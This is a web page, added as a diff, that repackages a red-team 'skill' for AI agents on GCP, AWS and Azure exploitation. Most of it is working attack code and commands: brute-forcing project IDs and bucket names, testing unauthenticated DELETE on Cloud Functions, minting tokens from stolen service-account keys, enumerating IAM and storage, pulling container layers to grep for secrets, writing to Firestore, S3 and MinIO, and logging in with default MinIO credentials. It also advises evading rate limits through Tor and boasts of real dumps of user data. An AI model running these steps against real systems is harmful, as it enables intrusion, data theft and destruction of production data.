@@ -1,0 +1,204 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="GCP/AWS/Azure cloud exploitation -- Cloud Functions, Firestore, Cloud Run, S3, MinIO, Blob Storage, SA keys">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Cloud IAM Deep -- Cloud Functions, Storage, IAM Exploitation · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Cloud IAM Deep -- Cloud Functions, Storage, IAM Exploitation</h1>
+<p class="lede">GCP/AWS/Azure cloud exploitation -- Cloud Functions, Firestore, Cloud Run, S3, MinIO, Blob Storage, SA keys</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-cloud-iam-deep-4ec8ad89e7/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-cloud-iam-deep-4ec8ad89e7-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/cloud-iam-deep/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/cloud-iam-deep/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>After finding Firebase API keys, Supabase keys, or GCP SA keys</li><li>When a target uses serverless (Cloud Functions, Cloud Run)</li><li>After finding S3 bucket names or MinIO instances</li><li>One SA key can escalate to full cloud access</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>python3</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -s &quot;https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=$API_KEY&quot;   -H &quot;Content-Type: application/json&quot;   -d &#x27;{&quot;email&quot;:&quot;attacker@domain.com&quot;,&quot;password&quot;:&quot;Senha123!&quot;,&quot;returnSecureToken&quot;:true}&#x27;</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Cloud Functions URL Patterns (GCP)</h4><pre><code>https://{REGION}-{PROJECT_ID}.cloudfunctions.net/{FUNCTION_NAME}
+https://us-central1-{PROJECT_ID}.cloudfunctions.net/api/feed</code></pre><h4>PROJECT_ID Discovery</h4><pre><code class="language-python">projects = [&quot;empresa&quot;, &quot;empresa-app&quot;, &quot;empresa-prod&quot;, &quot;empresa-dev&quot;,
+            &quot;empresa-1&quot;, &quot;empresa-12345&quot;, &quot;app-empresa&quot;, &quot;admin-1a2b3&quot;]
+regions = [&quot;us-central1&quot;, &quot;us-east1&quot;, &quot;southamerica-east1&quot;, &quot;europe-west1&quot;]
+
+for proj in projects:
+    for region in regions:
+        url = f&quot;https://{region}-{proj}.cloudfunctions.net/api/feed?limit=1&quot;
+        try:
+            r = requests.get(url, timeout=5)
+            if r.status_code != 404 and len(r.text) &gt; 20:
+                print(f&quot;DONE {url} -&gt; {r.status_code}&quot;)
+        except:
+            pass</code></pre><h4>Testing HTTP Methods Without Auth</h4><pre><code class="language-python">methods = {
+    &quot;GET&quot;: requests.get,
+    &quot;POST&quot;: lambda u: requests.post(u, json={&quot;test&quot;: &quot;test&quot;}),
+    &quot;PUT&quot;: lambda u: requests.put(u, json={&quot;test&quot;: &quot;test&quot;}),
+    &quot;DELETE&quot;: lambda u: requests.delete(u),
+}
+
+for method_name, method_func in methods.items():
+    try:
+        r = method_func(url)
+        if r.status_code not in [401, 403, 404, 405]:
+            print(f&quot;WARN {method_name} {url} -&gt; {r.status_code} (ACCEPTED!)&quot;)
+    except:
+        pass</code></pre><p><strong>Real-world case (CRITICAL)</strong>: 6 Cloud Functions from fitness tech platform:</p><ul><li>GET without auth -- dump of 15,800+ posts, 389+ users, real student data</li><li>DELETE without auth -- confirmed destruction of production data</li><li>Reflected CORS on ALL 6 functions -- drive-by attack possible</li><li>705 PDF tokens leaked</li></ul><h4>Source Code Buckets (gcf-sources-*)</h4><pre><code>gcf-sources-{PROJECT_NUMBER}-{REGION}
+gcf-v2-sources-{PROJECT_NUMBER}-{REGION}</code></pre><p>With SA key read permission:</p><pre><code class="language-javascript">const {Storage} = require(&#x27;@google-cloud/storage&#x27;);
+const storage = new Storage({credentials: sa});
+const bucket = storage.bucket(&#x27;gcf-sources-706681009423-us-central1&#x27;);
+const [files] = await bucket.getFiles();
+for (const f of files.filter(f =&gt; f.name.endsWith(&#x27;.zip&#x27;))) {
+    await f.download({destination: &#x27;/tmp/&#x27; + f.name.replace(/\//g, &#x27;_&#x27;)});
+}</code></pre><h4>Service Account Key -&gt; GCP Token Generation</h4><pre><code class="language-python">import json, base64, time, requests
+from cryptography.hazmat.primitives import hashes, serialization
+from cryptography.hazmat.primitives.asymmetric import padding as pad
+from cryptography.hazmat.backends import default_backend
+
+def get_gcp_token(sa_key):
+    &quot;&quot;&quot;Generates a GCP access token from an SA key.&quot;&quot;&quot;
+    now = int(time.time())
+    header = base64.urlsafe_b64encode(
+        json.dumps({&quot;alg&quot;:&quot;RS256&quot;,&quot;typ&quot;:&quot;JWT&quot;}).encode()
+    ).rstrip(b&#x27;=&#x27;).decode()
+    claims = {
+        &quot;iss&quot;: sa_key[&#x27;client_email&#x27;],
+        &quot;scope&quot;: &quot;https://www.googleapis.com/auth/cloud-platform&quot;,
+        &quot;aud&quot;: sa_key[&#x27;token_uri&#x27;],
+        &quot;iat&quot;: now,
+        &quot;exp&quot;: now + 3600
+    }
+    payload = base64.urlsafe_b64encode(json.dumps(claims).encode()).rstrip(b&#x27;=&#x27;).decode()
+    key = load_pem_private_key(
+        sa_key[&#x27;private_key&#x27;].encode(), password=None, backend=default_backend()
+    )
+    signature = base64.urlsafe_b64encode(
+        key.sign(f&#x27;{header}.{payload}&#x27;.encode(), pad.PKCS1v15(), hashes.SHA256())
+    ).rstrip(b&#x27;=&#x27;).decode()
+
+    resp = requests.post(sa_key[&#x27;token_uri&#x27;],
+        data=f&#x27;grant_type=urn:ietf:params:oauth:grant-type:jwt-bearer&amp;assertion={header}.{payload}.{signature}&#x27;.encode(),
+        headers={&#x27;Content-Type&#x27;:&#x27;application/x-www-form-urlencoded&#x27;}, timeout=10)
+    return resp.json()[&#x27;access_token&#x27;]
+
+# List IAM policy (find owners/admins)
+r = requests.get(
+    f&#x27;https://cloudresourcemanager.googleapis.com/v1/projects/{project_id}:getIamPolicy&#x27;,
+    headers={&#x27;Authorization&#x27;: f&#x27;Bearer {token}&#x27;}
+)
+for binding in r.json().get(&#x27;bindings&#x27;, []):
+    if binding[&#x27;role&#x27;] in [&#x27;roles/owner&#x27;, &#x27;roles/editor&#x27;]:
+        print(f&quot;ROLE {binding[&#x27;role&#x27;]}: {binding[&#x27;members&#x27;]}&quot;)
+
+# List Storage buckets
+r = requests.get(
+    f&#x27;https://storage.googleapis.com/storage/v1/b?project={project_id}&#x27;,
+    headers={&#x27;Authorization&#x27;: f&#x27;Bearer {token}&#x27;}
+)
+for bucket in r.json().get(&#x27;items&#x27;, []):
+    print(f&quot;BUCKET {bucket[&#x27;name&#x27;]}&quot;)
+
+# Test Firestore access
+r = requests.get(
+    f&#x27;https://firestore.googleapis.com/v1/projects/{project_id}/databases/(default)/documents&#x27;,
+    headers={&#x27;Authorization&#x27;: f&#x27;Bearer {token}&#x27;}
+)
+if r.status_code == 200:
+    print(&quot;FIRESTORE ACCESSIBLE&quot;)</code></pre><h4>Firebase Open SignUp</h4><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -s &quot;https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=$API_KEY&quot;   -H &quot;Content-Type: application/json&quot;   -d &#x27;{&quot;email&quot;:&quot;attacker@domain.com&quot;,&quot;password&quot;:&quot;Senha123!&quot;,&quot;returnSecureToken&quot;:true}&#x27;</code></pre><h4>Firestore Public Access Test</h4><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -s &quot;https://firestore.googleapis.com/v1/projects/$PROJECT_ID/databases/(default)/documents/users?key=$API_KEY&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://firestore.googleapis.com/v1/projects/$PROJECT_ID/databases/(default)/documents/stores?key=$API_KEY&quot;
+
+# Test WRITE
+curl --max-time 30 --connect-timeout 10 -X PATCH &quot;https://firestore.googleapis.com/v1/projects/$PROJECT_ID/databases/(default)/documents/stores/ID?updateMask.fieldPaths=fieldName&quot;   -H &quot;Content-Type: application/json&quot;   -d &#x27;{&quot;fields&quot;:{&quot;fieldName&quot;:{&quot;stringValue&quot;:&quot;test&quot;}}}&#x27;</code></pre><p><strong>Real-world case (CRITICAL)</strong>: Delivery platform -- 3 Firebase projects:</p><ul><li>4,000 stores (CNPJ, GPS, phone, menu) + PATCH write confirmed</li><li>204K WhatsApp conversations, 173K customer phone numbers</li><li>1K+ public MP3 audio files in Storage</li></ul><h4>Cloud Run Service Listing</h4><pre><code class="language-javascript">const {v2} = require(&#x27;@google-cloud/run&#x27;);
+const client = new v2.ServicesClient({credentials: sa});
+const [services] = await client.listServices({
+    parent: &#x27;projects/&#x27; + projectId + &#x27;/locations/us-central1&#x27;
+});
+for (const svc of services) {
+    console.log(svc.name, svc.uri, svc.ingress);
+}</code></pre><h4>Artifact Registry Image Download and Analysis</h4><pre><code class="language-python"># List repositories
+r = requests.get(
+    f&#x27;https://artifactregistry.googleapis.com/v1/projects/{project}/locations/{region}/repositories&#x27;,
+    headers={&#x27;Authorization&#x27;: f&#x27;Bearer {token}&#x27;}
+)
+
+# Download specific image manifest
+digest = &quot;sha256:XXXXX&quot;
+r = requests.get(
+    f&#x27;https://{region}-docker.pkg.dev/v2/{project}/{repo}/{image}/manifests/{digest}&#x27;,
+    headers={&#x27;Authorization&#x27;: f&#x27;Bearer {token}&#x27;,
+             &#x27;Accept&#x27;: &#x27;application/vnd.docker.distribution.manifest.v2+json&#x27;}
+)
+
+# Download layers
+for i, layer in enumerate(r.json().get(&#x27;layers&#x27;, [])):
+    r2 = requests.get(
+        f&#x27;https://{region}-docker.pkg.dev/v2/{project}/{repo}/{image}/blobs/{layer[&quot;digest&quot;]}&#x27;,
+        headers={&#x27;Authorization&#x27;: f&#x27;Bearer {token}&#x27;}
+    )
+    with open(f&#x27;/tmp/layer_{i}.tar.gz&#x27;, &#x27;wb&#x27;) as f:
+        f.write(r2.content)
+
+# Extract and search for secrets
+# tar -xzf layer.tar.gz
+# grep -rE &quot;MIGRATION_TOKEN|APP_KEY|DB_PASSWORD&quot; .</code></pre><h4>S3 Bucket Enumeration and Upload Testing</h4><pre><code class="language-bash"># Test if bucket is public
+curl --max-time 30 --connect-timeout 10 -s &quot;http://bucket-name.s3.amazonaws.com/&quot;
+
+# Upload (if writable)
+curl --max-time 30 --connect-timeout 10 -X PUT &quot;http://bucket-name.s3.amazonaws.com/test.txt&quot;   -H &quot;Content-Type: text/plain&quot; -d &quot;pwned&quot;
+
+# Test common bucket names
+for b in &quot;target&quot; &quot;target-prod&quot; &quot;target-dev&quot; &quot;target-images&quot; &quot;target-uploads&quot;          &quot;target-backup&quot; &quot;target-media&quot; &quot;download.target.com&quot; &quot;static.target.com&quot;; do
+  r=$(curl --max-time 30 --connect-timeout 10 -sk -o /dev/null -w &quot;%{http_code}&quot; &quot;https://$b.s3.amazonaws.com/&quot; 2&gt;/dev/null)
+  [ &quot;$r&quot; != &quot;404&quot; ] &amp;&amp; echo &quot;$b -&gt; HTTP $r&quot;
+done</code></pre><h4>MinIO Health Check and Admin API</h4><pre><code class="language-bash"># Health check
+curl --max-time 30 --connect-timeout 10 -sI &quot;http://host:9000/minio/health/live&quot;
+
+# Admin API
+curl --max-time 30 --connect-timeout 10 -s &quot;http://host:9000/minio/admin/v3/info&quot;
+
+# Web console login (port 9001)
+curl --max-time 30 --connect-timeout 10 -X POST &quot;http://host:9001/api/v1/login&quot;   -H &quot;Content-Type: application/json&quot;   -d &#x27;{&quot;accessKey&quot;:&quot;minioadmin&quot;,&quot;secretKey&quot;:&quot;minioadmin&quot;}&#x27;
+
+# List bucket objects
+curl --max-time 30 --connect-timeout 10 -s &quot;http://host:9000/bucket-name?list-type=2&quot;
+
+# Upload
+curl --max-time 30 --connect-timeout 10 -X PUT &quot;http://host:9000/bucket-name/file.html&quot;   -H &quot;Content-Type: text/html; charset=utf-8&quot; -d &quot;&lt;h1&gt;Pwned&lt;/h1&gt;&quot;</code></pre><h4>Azure Blob Storage Testing</h4><pre><code class="language-bash"># URL pattern: https://{storage_account}.blob.core.windows.net/{container}
+curl --max-time 30 --connect-timeout 10 -s &quot;https://storageaccount.blob.core.windows.net/container?restype=container&amp;comp=list&quot;</code></pre><h4>Pitfalls</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Issue</th><th scope="col" style="text-align:left">Solution</th></tr></thead><tbody><tr><td style="text-align:left">SA key revoked</td><td style="text-align:left">Monitor usage, rotate keys carefully</td></tr><tr><td style="text-align:left">Rate limiting</td><td style="text-align:left">Space requests, rotate IP via Tor</td></tr><tr><td style="text-align:left">False positive project IDs</td><td style="text-align:left">Verify with simple GET before deep testing</td></tr><tr><td style="text-align:left">Cloud Run ingress=internal</td><td style="text-align:left">Only accessible from VPC; need VPN</td></tr></tbody></table></div><h4>Verification</h4><pre><code class="language-bash"># Verify SA key works
+python3 -c &quot;from google.oauth2 import service_account; creds = service_account.Credentials.from_service_account_file(&#x27;sa.json&#x27;); print(creds.valid)&quot;
+# Verify Cloud Function
+curl --max-time 30 --connect-timeout 10 -s &quot;https://us-central1-PROJECT.cloudfunctions.net/FUNC&quot; | head -5</code></pre></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/cloud-iam-deep">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>cloud-iam-deep</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 c263214eef37585ba84cdd04425a7d7b7461513aeb206e025cc5732fac52a3b7</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
